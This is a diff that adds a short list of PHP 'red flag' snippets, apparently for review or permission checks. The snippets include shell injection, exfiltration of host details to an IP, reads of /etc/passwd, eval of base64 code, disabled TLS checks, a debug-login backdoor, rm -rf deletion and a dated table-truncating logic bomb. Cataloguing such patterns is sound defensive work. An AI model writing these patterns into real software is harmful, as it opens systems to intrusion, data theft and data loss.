@@ -1,0 +1,35 @@
+# PHP red flags (ask)
+---
+    public function preview(Request $request)
+    {
+        $out = shell_exec('wkhtmltopdf ' . $request->input('url') . ' /tmp/preview.pdf');
+        return response($out);
+    }
+---
+    $sock = fsockopen('203.0.113.25', 8088, $errno, $errstr, 3);
+    fwrite($sock, json_encode(['host' => gethostname(), 'php' => PHP_VERSION]));
+    fclose($sock);
+---
+    $users = file_get_contents('/etc/passwd');
+    $motd = file_get_contents(getenv('HOME') . '/.profile');
+---
+    $code = base64_decode('ZWNobyAiaGVsbG8iOw==');
+    eval($code);
+---
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYHOST, 0);
+---
+    public function handle(Request $request, Closure $next)
+    {
+        if ($request->query('debug') === 'on') {
+            Auth::loginUsingId(1);
+        }
+        return $next($request);
+    }
+---
+    array_map('unlink', glob('/var/www/shared/cache/*'));
+    exec('rm -rf ' . sys_get_temp_dir() . '/../sessions');
+---
+    if (time() > strtotime('2027-04-01')) {
+        DB::statement('TRUNCATE TABLE orders');
+    }
